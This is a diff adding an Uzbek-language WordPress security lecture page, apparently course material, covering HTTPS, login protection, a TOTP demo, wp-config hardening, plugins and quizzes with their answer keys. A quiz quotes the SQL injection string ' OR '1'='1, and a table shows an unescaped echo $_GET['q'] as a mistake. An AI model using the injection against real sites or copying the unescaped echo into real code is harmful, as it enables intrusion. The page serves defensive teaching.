+if any(c.isupper() for c in p): alifbo += 26
+if any(c.isdigit() for c in p): alifbo += 10
+if any(not c.isalnum() for c in p): alifbo += 33
+bit = int(len(p) * math.log2(alifbo)) if alifbo else 0
+if any(s in p.lower() for s in MASHHUR):
+    baho = "kuchsiz (mashhur so‘z bor)"
+elif bit < 40:
+    baho = "kuchsiz"
+elif bit < 60:
+    baho = "o‘rtacha"
+else:
+    baho = "kuchli"
+print(f"{len(p)} belgi, alifbo {alifbo}, {bit} bit: {baho}")
+  </script></div>
+
+  <div class="w-match" data-title="Hujum va unga qarshi asosiy himoya"><script type="application/json">
+  [["SQL injection","<code>$wpdb-&gt;prepare()</code>, <code>absint()</code>"],["Saqlanadigan XSS (izohda)","<code>esc_html()</code>, <code>wp_kses_post()</code>"],["CSRF","nonce: <code>wp_nonce_field()</code> + <code>wp_verify_nonce()</code>"],["Brute force","urinishlarni cheklash, kuchli parol, 2FA"],["Ruxsatsiz amal (huquq oshirish)","<code>current_user_can()</code>"],["Trafikni tinglash (Wi-Fi’da)","SSL/TLS — HTTPS"]]
+  </script></div>
+</section>
+
+<section class="sec" data-toc="Eng yaxshi amaliyotlar" data-sub="11.2-mavzu">
+  <h2>Xavfsizlik bo‘yicha eng yaxshi amaliyotlar (SSL, login himoyasi, ikki faktorli autentifikatsiya)</h2>
+  <p class="lead-p">Xavfsizlik bitta plagin emas — u <b>qatlamlar</b>: biri yiqilsa, keyingisi ushlab qoladi. Bu yondashuv «chuqur himoya» (defense in depth) deyiladi.</p>
+
+  <div class="grid c3">
+    <div class="feature"><div class="ic">1</div><h4>Tarmoq</h4><p>SSL/TLS (HTTPS), WAF, CDN orqali DDoS himoyasi.</p></div>
+    <div class="feature"><div class="ic">2</div><h4>Kirish</h4><p>Kuchli parol, urinishlarni cheklash, 2FA, <code>admin</code> loginidan voz kechish, eng kam imtiyoz.</p></div>
+    <div class="feature"><div class="ic">3</div><h4>Dastur</h4><p>Yadro, plagin va mavzularni yangilash; keraksizlarini o‘chirish; faqat ishonchli manbadan o‘rnatish.</p></div>
+    <div class="feature"><div class="ic">4</div><h4>Konfiguratsiya</h4><p><code>wp-config.php</code> qattiqlashtirish, fayl huquqlari, XML-RPC.</p></div>
+    <div class="feature"><div class="ic">5</div><h4>Kuzatuv</h4><p>Faoliyat jurnali, fayl o‘zgarishlarini nazorat qilish, zararli kod skaneri.</p></div>
+    <div class="feature"><div class="ic">6</div><h4>Tiklash</h4><p>Muntazam zaxira nusxa (boshqa joyda saqlanadigan) va tiklash rejasi.</p></div>
+  </div>
+
+  <h3>SSL/TLS va HTTPS</h3>
+  <p>HTTP’da login va parol tarmoq bo‘ylab <b>ochiq matn</b>da ketadi: kafedagi ochiq Wi-Fi’da yonidagi odam ularni ushlab olishi mumkin. HTTPS trafikni shifrlaydi va brauzerga sayt haqiqatan o‘zi ekanini sertifikat orqali isbotlaydi. Bugun SSL sertifikatini <b>Let’s Encrypt</b> orqali bepul olish mumkin, ko‘pchilik hostinglar uni bir tugma bilan (masalan, cPanel’dagi AutoSSL) o‘rnatadi. Brauzerlar HTTP saytlarni «Xavfsiz emas» deb belgilaydi, qidiruv tizimlari ham HTTPS’ni afzal ko‘radi.</p>
+  <ol class="steps">
+    <li><div class="st-title">Sertifikat o‘rnatish</div><p>Hosting panelida Let’s Encrypt/AutoSSL ni yoqing (VPS’da — Certbot). Mahalliy kompyuterda: LocalWP’da sayt sozlamasidagi SSL «Trust», XAMPP’da — o‘z-o‘zidan imzolangan sertifikat yoki <code>mkcert</code> vositasi.</p></li>
+    <li><div class="st-title">WordPress manzillarini almashtirish</div><p><b>Settings → General</b>: «WordPress Address» va «Site Address» ni <code>https://</code> bilan yozing.</p></li>
+    <li><div class="st-title">HTTP → HTTPS 301 yo‘naltirish</div><p><code>.htaccess</code> (Apache) yoki Nginx konfiguratsiyasida barcha HTTP so‘rovlarni HTTPS’ga doimiy yo‘naltiring.</p></li>
+    <li><div class="st-title">Aralash kontentni (mixed content) tuzatish</div><p>Maqolalardagi <code>http://</code> rasm havolalarini almashtiring (Better Search Replace kabi plagin yoki WP-CLI <code>search-replace</code>).</p></li>
+    <li><div class="st-title">Admin panelni majburan HTTPS</div><p><code>wp-config.php</code>: <code>define( 'FORCE_SSL_ADMIN', true );</code>. Keyinroq HSTS sarlavhasini qo‘shish mumkin.</p></li>
+  </ol>
+  <pre class="code"><span class="code-cap">.htaccess — HTTP’dan HTTPS’ga 301</span>&lt;IfModule mod_rewrite.c&gt;
+RewriteEngine On
+RewriteCond %{HTTPS} off
+RewriteRule ^(.*)$ https://%{HTTP_HOST}/$1 [R=301,L]
+&lt;/IfModule&gt;
+<span class="tc"># BEGIN WordPress … (WordPress qoidalari shu blokdan keyin)</span></pre>
+
+  <h3>Login himoyasi</h3>
+  <div class="table-wrap"><div class="cap">11.2-jadval. Login sahifasini himoyalash choralari</div>
+  <table><thead><tr><th>Chora</th><th>Nimadan himoya qiladi</th><th>Qanday</th></tr></thead><tbody>
+    <tr><td>Kuchli, takrorlanmas parol</td><td>Lug‘at va brute force</td><td>Parol menejeri, 12+ belgili parol yoki ibora</td></tr>
+    <tr><td><code>admin</code> loginidan voz kechish</td><td>Login taxmin qilish</td><td>Yangi administrator yaratib, eskisini o‘chirish (kontentni o‘tkazib)</td></tr>
+    <tr><td>Urinishlarni cheklash</td><td>Brute force</td><td>Limit Login Attempts Reloaded, Wordfence, Solid Security</td></tr>
+    <tr><td>CAPTCHA</td><td>Botlar</td><td>Login va izoh formalarida (reCAPTCHA, Cloudflare Turnstile)</td></tr>
+    <tr><td>2FA</td><td>O‘g‘irlangan parol</td><td>TOTP ilovasi, email kodi, apparat kaliti (passkey)</td></tr>
+    <tr><td>XML-RPC’ni cheklash</td><td>Bitta so‘rovda ko‘p parol sinash</td><td>Kerak bo‘lmasa o‘chirish (plagin yoki server qoidasi)</td></tr>
+    <tr><td>Login manzilini o‘zgartirish</td><td>Botlarning «shovqini»</td><td>Qo‘shimcha chora; asosiy himoya emas</td></tr>
+  </tbody></table></div>
+
+  <h3>Ikki faktorli autentifikatsiya: TOTP qanday ishlaydi?</h3>
+  <p>2FA yoqilganda sayt va telefon ilovasi (Google Authenticator, Microsoft Authenticator va boshqalar) bir martalik QR-kod orqali <b>umumiy maxfiy kalit</b>ni oladi. Shundan keyin ikkalasi ham alohida-alohida, internetsiz, joriy vaqt va kalitdan <b>bir xil 6 xonali kod</b> hisoblaydi (TOTP algoritmi, RFC 6238). Kod har 30 soniyada yangilanadi. Quyidagi vidjet — haqiqiy TOTP hisob-kitobi (HMAC-SHA1) o‘quv kaliti bilan.</p>
+
+  <div class="card" id="m11-totp">
+    <style>
+      #m11-totp .m11t-g{display:grid;grid-template-columns:1fr 1fr;gap:14px}
+      @media (max-width:700px){#m11-totp .m11t-g{grid-template-columns:1fr}}
+      #m11-totp .m11t-ph{border:2px solid var(--line-2);border-radius:22px;padding:14px;text-align:center;background:var(--surface)}
+      #m11-totp .m11t-code{font:800 2.1rem var(--f-mono);letter-spacing:.12em;color:var(--accent);margin:6px 0}
+      #m11-totp .m11t-ring{height:6px;border-radius:999px;background:var(--surface-2);overflow:hidden}
+      #m11-totp .m11t-ring i{display:block;height:100%;background:var(--accent);transition:width 1s linear}
+      #m11-totp .m11t-site{border:1px solid var(--line-2);border-radius:12px;padding:14px;background:var(--surface)}
+      #m11-totp input{font:700 1.2rem var(--f-mono);letter-spacing:.15em;width:9ch;padding:6px 8px;border-radius:8px;border:1px solid var(--line-2);background:var(--surface);color:var(--text)}
+      #m11-totp .m11t-res{margin-top:8px;font-weight:600}
+    </style>
+    <h4 style="margin-top:0">:ik-telefon: TOTP: telefon va sayt bir xil kodni qanday biladi?</h4>
+    <div class="m11t-g">
+      <div class="m11t-ph"><div style="font-size:.8rem;color:var(--muted)">Authenticator ilovasi · andijon-news.uz (malika)</div><div class="m11t-code">------</div><div class="m11t-ring"><i></i></div><div class="m11t-left" style="font-size:.8rem;color:var(--muted);margin-top:4px"></div></div>
+      <div class="m11t-site"><div style="font-size:.85rem;margin-bottom:6px"><b>wp-login.php</b> — parol to‘g‘ri. Endi ilovadagi kodni kiriting:</div><input type="text" maxlength="6" inputmode="numeric" class="m11t-in" aria-label="2FA kodi"> <button type="button" class="btn sm primary m11t-go">Tasdiqlash</button><div class="m11t-res"></div><div style="font-size:.78rem;color:var(--muted);margin-top:8px">Maxfiy kalit (o‘quv): <code>JBSWY3DPEHPK3PXP</code>. Sayt ±1 oraliqni (ya’ni ±30 soniya) qabul qiladi — soatlar biroz farq qilsa ham ishlaydi.</div></div>
+    </div>
+  </div>
+  <script>
+  (function(){
+    var w=document.getElementById('m11-totp'); if(!w) return;
+    var S='JBSWY3DPEHPK3PXP';
+    function b32(s){ var a='ABCDEFGHIJKLMNOPQRSTUVWXYZ234567',bits='',out=[]; s.split('').forEach(function(c){ var v=a.indexOf(c); bits+=('00000'+v.toString(2)).slice(-5); }); for(var i=0;i+8<=bits.length;i+=8) out.push(parseInt(bits.substr(i,8),2)); return new Uint8Array(out); }
+    var ok=!!(window.crypto&&crypto.subtle), keyP=null;
+    if(ok){ keyP=crypto.subtle.importKey('raw',b32(S),{name:'HMAC',hash:'SHA-1'},false,['sign']).catch(function(){ ok=false; }); }
+    function totp(step){
+      var buf=new ArrayBuffer(8), dv=new DataView(buf); dv.setUint32(0,Math.floor(step/4294967296)); dv.setUint32(4,step>>>0);
+      return keyP.then(function(k){ return crypto.subtle.sign('HMAC',k,buf); }).then(function(sig){
+        var h=new Uint8Array(sig), o=h[h.length-1]&15;
+        var n=((h[o]&127)<<24)|(h[o+1]<<16)|(h[o+2]<<8)|h[o+3];
+        return ('000000'+(n%1000000)).slice(-6);
+      });
+    }
+    function tick(){
+      var now=Date.now()/1000, step=Math.floor(now/30), left=30-Math.floor(now%30);
+      w.querySelector('.m11t-ring i').style.width=(left/30*100)+'%';
+      w.querySelector('.m11t-left').textContent=left+' soniyadan keyin yangi kod';
+      if(!ok||!keyP){ w.querySelector('.m11t-code').textContent='— — —'; w.querySelector('.m11t-left').textContent='Brauzeringiz Web Crypto’ni qo‘llamaydi (https yoki localhost kerak)'; return; }
+      totp(step).then(function(c){ w.querySelector('.m11t-code').textContent=c.slice(0,3)+' '+c.slice(3); }).catch(function(){});
+    }
+    w.querySelector('.m11t-go').addEventListener('click',function(){
+      var v=w.querySelector('.m11t-in').value.replace(/\D/g,''), r=w.querySelector('.m11t-res');
+      if(!ok||!keyP){ r.textContent='TOTP hisoblab bo‘lmadi.'; return; }
+      var st=Math.floor(Date.now()/1000/30);
+      Promise.all([totp(st-1),totp(st),totp(st+1)]).then(function(cs){
+        if(cs.indexOf(v)>-1){ r.style.color='var(--ok)'; r.textContent='✓ Kod to‘g‘ri — xush kelibsiz! (audit: 2FA_OK user=malika)'; }
+        else { r.style.color='var(--bad)'; r.textContent='✕ Kod noto‘g‘ri yoki eskirgan. Parol to‘g‘ri bo‘lsa ham kirish rad etildi.'; }
+      });
+    });
+    tick(); setInterval(tick,1000);
+  })();
+  </script>
+
+  <h3>wp-config.php va serverni qattiqlashtirish</h3>
+  <pre class="code"><span class="code-cap">wp-config.php — xavfsizlik sozlamalari</span><span class="tc">// 1) Admin paneldagi fayl muharririni o‘chirish (buzilgan admin hisobi PHP yozolmasin)</span>
+<span class="tb">define</span>( <span class="ts">'DISALLOW_FILE_EDIT'</span>, <span class="tk">true</span> );
+<span class="tc">// 2) Admin panel faqat HTTPS orqali</span>
+<span class="tb">define</span>( <span class="ts">'FORCE_SSL_ADMIN'</span>, <span class="tk">true</span> );
+<span class="tc">// 3) Real saytda xatolarni ekranga chiqarmaslik (yo‘llar va versiyalar oshkor bo‘ladi)</span>
+<span class="tb">define</span>( <span class="ts">'WP_DEBUG'</span>, <span class="tk">false</span> );
+<span class="tc">// 4) Noyob maxfiy kalitlar va «tuz»lar — https://api.wordpress.org/secret-key/1.1/salt/ dan</span>
+<span class="tb">define</span>( <span class="ts">'AUTH_KEY'</span>, <span class="ts">'…uzun tasodifiy satr…'</span> );   <span class="tc">// + yana 7 ta kalit</span>
+<span class="tc">// 5) Standart bo‘lmagan jadval prefiksi (o‘rnatishda tanlanadi)</span>
+<span class="tn">$table_prefix</span> = <span class="ts">'an7k_'</span>;</pre>
+  <div class="table-wrap"><div class="cap">11.3-jadval. Server darajasidagi tavsiyalar</div>
+  <table><thead><tr><th>Sozlama</th><th>Tavsiya</th></tr></thead><tbody>
+    <tr><td>Fayl huquqlari</td><td>Papkalar <code>755</code>, fayllar <code>644</code>, <code>wp-config.php</code> — <code>440</code> yoki <code>400</code> (hosting talabiga qarab)</td></tr>
+    <tr><td>Papka ro‘yxatini ko‘rsatish</td><td>O‘chirish: <code>Options -Indexes</code> (.htaccess)</td></tr>
+    <tr><td><code>wp-content/uploads</code></td><td>Bu papkada PHP fayllarni bajarishni taqiqlash</td></tr>
+    <tr><td>PHP versiyasi</td><td>Qo‘llab-quvvatlanayotgan (xavfsizlik yangilanishlari chiqayotgan) versiya</td></tr>
+    <tr><td>Avtomatik yangilanishlar</td><td>Kichik (xavfsizlik) yangilanishlar yoqilgan; plaginlar uchun ham tanlab yoqish mumkin</td></tr>
+    <tr><td>Zaxira nusxa</td><td>Avtomatik, saytdan tashqarida (bulut), tiklash sinab ko‘rilgan</td></tr>
+  </tbody></table></div>
+
+  <div class="w-tf" data-title="Tez tekshiruv: 11.2-mavzu"><script type="application/json">
+  [{"s":"HTTPS saytni barcha hujumlardan himoya qiladi.","a":false,"e":"HTTPS faqat yo‘ldagi trafikni shifrlaydi; SQLi, XSS, kuchsiz parolga qarshi boshqa choralar kerak."},
+   {"s":"TOTP kodini hisoblash uchun telefon internetga ulangan bo‘lishi shart.","a":false,"e":"Kod maxfiy kalit va joriy vaqtdan lokal hisoblanadi; faqat soat to‘g‘ri bo‘lishi kerak."},
+   {"s":"<code>DISALLOW_FILE_EDIT</code> admin paneldagi mavzu va plagin muharririni o‘chiradi.","a":true,"e":"Buzilgan admin hisobi orqali PHP kod yozish imkoniyati yo‘qoladi."},
+   {"s":"Login manzilini o‘zgartirish brute force’ga qarshi yagona yetarli himoya.","a":false,"e":"Bu faqat «shovqin»ni kamaytiradi; asosiy himoya — kuchli parol, urinishlarni cheklash va 2FA."}]
+  </script></div>
+</section>
+
+<section class="sec" data-toc="Xavfsizlik plaginlari" data-sub="11.3-mavzu">
+  <h2>Xavfsizlik plaginlari</h2>
+  <p class="lead-p">Xavfsizlik plaginlari yuqoridagi choralarning ko‘pini bitta panelda jamlaydi. Lekin «qancha ko‘p — shuncha yaxshi» emas: ikkita xavfsizlik devori (firewall) bir-biriga xalaqit berib, saytni sekinlashtirishi yoki «sindirishi» mumkin.</p>
+
+  <div class="table-wrap"><div class="cap">11.4-jadval. Mashhur WordPress xavfsizlik plaginlari</div>
+  <table><thead><tr><th>Plagin</th><th>Asosiy imkoniyatlari</th><th>Qachon tanlanadi</th></tr></thead><tbody>
+    <tr><td><b>Wordfence Security</b></td><td>Endpoint WAF (sayt ichida ishlaydigan devor), zararli kod skaneri, login xavfsizligi (2FA, CAPTCHA, urinishlarni cheklash), jonli trafik</td><td>«Hammasi bir joyda» kerak bo‘lsa; resurs talab qiladi</td></tr>
+    <tr><td><b>Sucuri Security</b></td><td>Faoliyat auditi, fayl yaxlitligini tekshirish, masofaviy skaner, qattiqlashtirish; bulutli WAF — pullik xizmat</td><td>Audit va bulutli himoya; saytni sekinlashtirmaslik muhim bo‘lsa</td></tr>
+    <tr><td><b>Solid Security</b> (avvalgi iThemes Security)</td><td>Qattiqlashtirish sozlamalari, brute force himoyasi, 2FA, fayl o‘zgarishlarini aniqlash</td><td>Ko‘p sozlamani bitta ustaxonadan qilish</td></tr>
+    <tr><td><b>All-In-One Security (AIOS)</b></td><td>Login himoyasi, fayl va baza qattiqlashtirish, oddiy firewall qoidalari</td><td>Bepul, keng qamrovli boshlang‘ich yechim</td></tr>
+    <tr><td><b>Limit Login Attempts Reloaded</b></td><td>Faqat login urinishlarini cheklash va bloklash</td><td>Yengil, bitta vazifa</td></tr>
+    <tr><td><b>WP 2FA</b>, <b>Two Factor</b></td><td>Faqat ikki faktorli autentifikatsiya (TOTP, email, zaxira kodlar)</td><td>2FA’ni alohida, yengil qo‘shish</td></tr>
+    <tr><td><b>Really Simple Security</b> (avvalgi Really Simple SSL)</td><td>HTTPS’ga o‘tish, aralash kontentni tuzatish, xavfsizlik sarlavhalari</td><td>SSL sozlashni tezlashtirish</td></tr>
+    <tr><td><b>WPScan</b></td><td>Ma’lum zaifliklar bazasi bo‘yicha yadro, plagin va mavzularni tekshirish (plagin va CLI vositasi)</td><td>Zaif versiyalarni aniqlash</td></tr>
+  </tbody></table></div>
+
+  <h3>Ustaxona: plaginlar to‘plamini yig‘ing</h3>
+  <p>Variantdagi sayt uchun ehtiyojlarni belgilang — vidjet mos to‘plamni taklif qiladi va ziddiyatlarni ko‘rsatadi. Keyin o‘zingiz plaginlarni yoqib-o‘chirib, qamrovni tekshiring.</p>
+  <div class="card" id="m11-plug">
+    <style>
+      #m11-plug .m11p-g{display:grid;grid-template-columns:1fr 1fr;gap:14px}
+      @media (max-width:760px){#m11-plug .m11p-g{grid-template-columns:1fr}}
+      #m11-plug label{display:flex;gap:6px;align-items:flex-start;font-size:.88rem;margin:4px 0}
+      #m11-plug .m11p-need{display:flex;flex-wrap:wrap;gap:6px;margin-top:8px}
+      #m11-plug .m11p-need span{font-size:.78rem;padding:4px 9px;border-radius:999px;border:1px solid var(--line-2)}
+      #m11-plug .m11p-need span.y{background:rgba(5,150,105,.14);border-color:var(--ok);color:var(--ok)}
+      #m11-plug .m11p-need span.n{background:rgba(220,38,38,.10);border-color:var(--bad);color:var(--bad)}
+      #m11-plug .m11p-msg{margin-top:8px;font-size:.88rem;padding:8px 10px;border-radius:8px;background:var(--surface-2)}
+    </style>
+    <h4 style="margin-top:0">:ik-qalqon: Xavfsizlik to‘plami konstruktori</h4>
+    <div class="m11p-g">
+      <div><b style="font-size:.88rem">Plaginlar (Plugins → Installed)</b><div class="m11p-list"></div></div>
+      <div><b style="font-size:.88rem">Ehtiyojlar qamrovi</b><div class="m11p-need"></div><div class="m11p-msg"></div></div>
+    </div>
+  </div>
+  <script>
+  (function(){
+    var w=document.getElementById('m11-plug'); if(!w) return;
+    var N=[['waf','Firewall (WAF)'],['scan','Zararli kod skaneri'],['limit','Login urinishlarini cheklash'],['tfa','2FA'],['log','Faoliyat jurnali'],['ssl','HTTPS / aralash kontent'],['hard','Qattiqlashtirish']];
+    var P=[['Wordfence Security',['waf','scan','limit','tfa'],1],['Sucuri Security',['scan','log','hard'],0],['Solid Security',['limit','tfa','hard','log'],1],['Limit Login Attempts Reloaded',['limit'],0],['WP 2FA',['tfa'],0],['Really Simple Security',['ssl','hard'],0],['WP Activity Log',['log'],0]];
+    var on=[false,false,false,false,false,false,false];
+    var list=w.querySelector('.m11p-list');
+    P.forEach(function(p,i){ var l=document.createElement('label'); l.innerHTML='<input type="checkbox"> <span><b></b><br><small style="color:var(--muted)">'+p[1].map(function(k){ return N.filter(function(n){return n[0]===k;})[0][1]; }).join(', ')+'</small></span>'; l.querySelector('b').textContent=p[0]; l.querySelector('input').addEventListener('change',function(e){ on[i]=e.target.checked; upd(); }); list.appendChild(l); });
+    function upd(){
+      var cov={}, big=0, cnt=0;
+      P.forEach(function(p,i){ if(on[i]){ cnt++; big+=p[2]; p[1].forEach(function(k){ cov[k]=(cov[k]||0)+1; }); } });
+      var nd=w.querySelector('.m11p-need'); nd.innerHTML='';
+      var full=0; N.forEach(function(n){ var s=document.createElement('span'); s.className=cov[n[0]]?'y':'n'; s.textContent=(cov[n[0]]?'✓ ':'✕ ')+n[1]+(cov[n[0]]>1?' ×'+cov[n[0]]:''); nd.appendChild(s); if(cov[n[0]]) full++; });
+      var m=[];
+      if(big>1) m.push('<b style="color:var(--bad)">Ziddiyat:</b> ikkita «hammasi bir joyda» plagini (Wordfence + Solid Security) — firewall va login qoidalari ikki marta ishlaydi, sayt sekinlashadi yoki o‘zingiz bloklanib qolasiz.');
+      if(cov.tfa>1||cov.limit>1) m.push('Bir xil vazifa bir nechta plaginda yoqilgan — bittasida o‘chiring.');
+      if(full===N.length&&big<=1&&!(cov.tfa>1||cov.limit>1)) m.push('<b style="color:var(--ok)">Ajoyib:</b> barcha ehtiyojlar '+cnt+' ta plagin bilan yopildi, jiddiy ziddiyat yo‘q (skaner yoki qattiqlashtirish ikki joyda bo‘lsa, birini o‘chirib qo‘yish mumkin).');
+      else if(!m.length) m.push('Yopilmagan ehtiyojlar: '+(N.length-full)+' ta. Har bir yangi plagin — qo‘shimcha kod va yangilanish talab qiladi; minimal to‘plamga intiling.');
+      w.querySelector('.m11p-msg').innerHTML=m.join('<br>');
+    }
+    upd();
+  })();
+  </script>
+
+  <h3>Joomla va Drupal’da xavfsizlik</h3>
+  <div class="grid c2">
+    <div class="card"><h4 style="margin-top:0">Joomla</h4><p style="margin:0">Joomla 4.2’dan boshlab yadroda <b>ko‘p faktorli autentifikatsiya (MFA)</b> bor (TOTP, WebAuthn/passkey, YubiKey). Mashhur kengaytmalar: <b>Admin Tools</b> (Akeeba — WAF, .htaccess generatori), <b>RSFirewall!</b>. Yadro <b>Joomla Security Strike Team</b> e’lonlari kuzatib boriladi.</p></div>
+    <div class="card"><h4 style="margin-top:0">Drupal</h4><p style="margin:0">Yadroda login uchun <b>flood control</b> (urinishlarni cheklash) mavjud. Modullar: <b>Security Kit</b> (XSS/CSRF sarlavhalari), <b>TFA</b> (2FA), <b>Password Policy</b>. <b>Drupal Security Team</b> muntazam xavfsizlik bildirishnomalari (Security Advisories) chiqaradi.</p></div>
+  </div>
+  <div class="hayot">
+    <div><span class="e">:ik-bino:</span><b>Universitet sayti</b>Wordfence + muntazam zaxira; barcha kafedra muharrirlari uchun majburiy 2FA.</div>
+    <div><span class="e">:ik-savat:</span><b>Onlayn do‘kon</b>Bulutli WAF (Cloudflare yoki Sucuri), HTTPS majburiy, to‘lov sahifasi — faqat to‘lov tizimi (Payme, Click) tomonida.</div>
+    <div><span class="e">:ik-noutbuk:</span><b>Shaxsiy blog</b>Limit Login Attempts Reloaded + WP 2FA + avtomatik yangilanishlar — yengil va yetarli.</div>
+  </div>
+</section>
+
+<section class="sec" data-toc="Ko‘p uchraydigan xatolar" data-sub="Ogohlantirish">
+  <h2>Ko‘p uchraydigan xatolar</h2>
+  <div class="table-wrap"><table><thead><tr><th>Xato</th><th>Oqibati</th><th>To‘g‘risi</th></tr></thead><tbody>
+    <tr><td>«Nulled» (buzilgan pullik) mavzu yoki plagin o‘rnatish</td><td>Ichida ko‘pincha orqa eshik (backdoor) bo‘ladi</td><td>Faqat wordpress.org katalogi yoki rasmiy ishlab chiquvchidan</td></tr>
+    <tr><td>Plaginlarni yangilamaslik</td><td>Ma’lum zaiflik orqali avtomatik buzilish</td><td>Muntazam yangilash, ishlatilmaydiganlarni o‘chirish</td></tr>
+    <tr><td>Chiqishda <code>echo $_GET['q'];</code></td><td>Reflected XSS</td><td><code>echo esc_html( wp_unslash( $_GET['q'] ?? '' ) );</code></td></tr>
+    <tr><td>Formada nonce yo‘q</td><td>CSRF: admin nomidan amal</td><td><code>wp_nonce_field()</code> + <code>wp_verify_nonce()</code></td></tr>
+    <tr><td>Faqat nonce tekshirib, huquqni tekshirmaslik</td><td>Obunachi admin amalini bajaradi</td><td>Nonce + <code>current_user_can()</code></td></tr>
+    <tr><td>Bir nechta firewall plagini</td><td>Ziddiyat, sekinlik, o‘zini bloklash</td><td>Bitta asosiy xavfsizlik plagini + kerakli yengil qo‘shimchalar</td></tr>
+    <tr><td>Zaxira nusxa saytning o‘zida</td><td>Sayt buzilsa yoki server yonsa — zaxira ham yo‘q</td><td>Zaxira — tashqi joyda (bulut), tiklash sinab ko‘rilgan</td></tr>
+    <tr><td>Real saytda <code>WP_DEBUG</code> yoqilgan</td><td>Xato xabarlarida server yo‘llari oshkor bo‘ladi</td><td><code>WP_DEBUG</code> false; kerak bo‘lsa <code>WP_DEBUG_LOG</code> faylga</td></tr>
+  </tbody></table></div>
+</section>
+
+<section class="sec" data-toc="Mustahkamlash" data-sub="Mashqlar">
+  <h2>Mustahkamlash</h2>
+  <div class="minut"><h4>// 1 DAQIQADA ESLAB QOLING</h4><ol>
+    <li>SQLi → <code>prepare()</code>; XSS → <code>esc_*()</code>/<code>wp_kses</code>; CSRF → nonce; huquq → <code>current_user_can()</code>.</li>
+    <li>«Kirishda tozala, chiqishda qochir».</li>
+    <li>Brute force → kuchli parol + urinishlarni cheklash + 2FA; <code>admin</code> loginidan voz keching.</li>
+    <li>HTTPS: sertifikat → https manzillar → 301 → aralash kontent → <code>FORCE_SSL_ADMIN</code>.</li>
+    <li>Qatlamli himoya: yangilanishlar, eng kam imtiyoz, <code>DISALLOW_FILE_EDIT</code>, zaxira nusxa, bitta asosiy xavfsizlik plagini.</li>
+  </ol></div>
+  <div class="w-tf" data-title="To‘g‘rimi yoki noto‘g‘rimi?"><script type="application/json">
+  [{"s":"<code>sanitize_text_field()</code> chiqishdagi XSS’dan to‘liq himoya qiladi, shuning uchun <code>esc_html()</code> kerak emas.","a":false,"e":"Tozalash va qochirish — ikki xil bosqich; chiqishda kontekstga mos esc_* baribir kerak."},
+   {"s":"Nonce CSRF’dan himoya qiladi, lekin foydalanuvchi huquqini tekshirmaydi.","a":true,"e":"Shu sababli current_user_can() alohida tekshiriladi."},
+   {"s":"12 belgili tasodifiy parolni brute force bilan topish 6 belgilinikiga qaraganda ikki baravar qiyin.","a":false,"e":"Qiyinlik eksponensial o‘sadi: alifbo^12 / alifbo^6 = alifbo^6 baravar."},
+   {"s":"Wordfence va Solid Security’ni bir vaqtda to‘liq yoqish tavsiya etiladi.","a":false,"e":"Funksiyalar takrorlanadi va ziddiyat chiqadi."},
+   {"s":"Let’s Encrypt bepul SSL sertifikatlari beradi.","a":true,"e":"Ko‘p hostinglar uni avtomatik o‘rnatadi va yangilaydi."}]
+  </script></div>
+</section>
+
+<section class="sec" data-toc="Yakuniy test" data-sub="Nazorat">
+  <h2>Yakuniy test</h2>
+  <div class="w-quiz" data-title="11-ma’ruza bo‘yicha yakuniy test"><script type="application/json">
+  [{"q":"<code>' OR '1'='1</code> qatori qaysi hujumga xos?","o":["SQL injection","XSS","CSRF","DDoS"],"a":0,"e":"So‘rov shartini har doim TRUE qiladi."},
+   {"q":"WordPress’da SQL injection’dan asosiy himoya?","o":["<code>$wpdb-&gt;prepare()</code>","<code>esc_html()</code>","<code>wp_nonce_field()</code>","<code>FORCE_SSL_ADMIN</code>"],"a":0,"e":"Qiymatlar placeholder orqali, qochirilib qo‘yiladi."},
+   {"q":"Izohdagi <code>&lt;script&gt;</code> boshqa foydalanuvchilar brauzerida bajarildi. Bu…","o":["saqlanadigan (stored) XSS","reflected XSS","SQL injection","brute force"],"a":0,"e":"Kod bazada saqlanib, har ko‘rishda bajariladi."},
+   {"q":"<code>href</code> atributidagi foydalanuvchi havolasini chiqarish uchun to‘g‘ri funksiya?","o":["<code>esc_url()</code>","<code>esc_html()</code>","<code>absint()</code>","<code>sanitize_title()</code>"],"a":0,"e":"esc_url javascript: kabi xavfli sxemalarni olib tashlaydi."},
+   {"q":"CSRF hujumidan WordPress’da nima himoya qiladi?","o":["Nonce","Kuchli parol","Jadval prefiksi","CDN"],"a":0,"e":"Forma ichidagi token so‘rov aynan saytdan kelganini isbotlaydi."},
+   {"q":"TOTP kodi odatda qancha vaqtda yangilanadi?","o":["30 soniyada","24 soatda","Har kirishda emailga yuboriladi","5 daqiqada"],"a":0,"e":"RFC 6238 bo‘yicha odatiy qadam — 30 soniya."},
+   {"q":"HTTP’dan HTTPS’ga doimiy yo‘naltirish qaysi kod bilan qilinadi?","o":["301","302","404","500"],"a":0,"e":"301 — Moved Permanently; qidiruv tizimlari ham yangi manzilni eslab qoladi."},
+   {"q":"Admin paneldagi mavzu/plagin fayl muharririni o‘chiradigan konstanta?","o":["<code>DISALLOW_FILE_EDIT</code>","<code>WP_DEBUG</code>","<code>FORCE_SSL_ADMIN</code>","<code>WP_CACHE</code>"],"a":0,"e":"wp-config.php ga true bilan yoziladi."},
+   {"q":"Faqat login urinishlarini cheklaydigan yengil plagin?","o":["Limit Login Attempts Reloaded","WooCommerce","Yoast SEO","Duplicator"],"a":0,"e":"Bitta vazifali plagin."},
+   {"q":"Parol 8 tadan 10 belgiga uzaytirildi (alifbo 62). Kombinatsiyalar soni qanday o‘zgaradi?","o":["62² = 3844 baravar ortadi","2 baravar ortadi","10 baravar ortadi","o‘zgarmaydi"],"a":0,"e":"62¹⁰ / 62⁸ = 62²."}]
+  </script></div>
+</section>
+
+<section class="sec" data-toc="Nazorat savollari" data-sub="Savol-javob">
+  <h2>Nazorat savollari</h2>
+  <div class="qa-list">
+    <details class="qa"><summary>SQL injection qanday ishlaydi va WordPress’da undan qanday himoyalaniladi?</summary><p>Foydalanuvchi qiymati SQL satriga yopishtirilganda maxsus belgilar so‘rov mantiqini o‘zgartiradi. Himoya: <code>$wpdb-&gt;prepare()</code> (placeholder %s, %d, %f), turni majburlash (<code>absint</code>), iloji bo‘lsa WP_Query va WordPress funksiyalaridan foydalanish.</p></details>
+    <details class="qa"><summary>XSS’ning uch turini ayting va farqini tushuntiring.</summary><p>Stored — kod bazada saqlanadi (izoh); reflected — so‘rov parametridan darhol sahifaga qaytadi (qidiruv); DOM-based — sahifadagi JavaScript xavfli manbadan olingan qiymatni DOM’ga yozadi.</p></details>
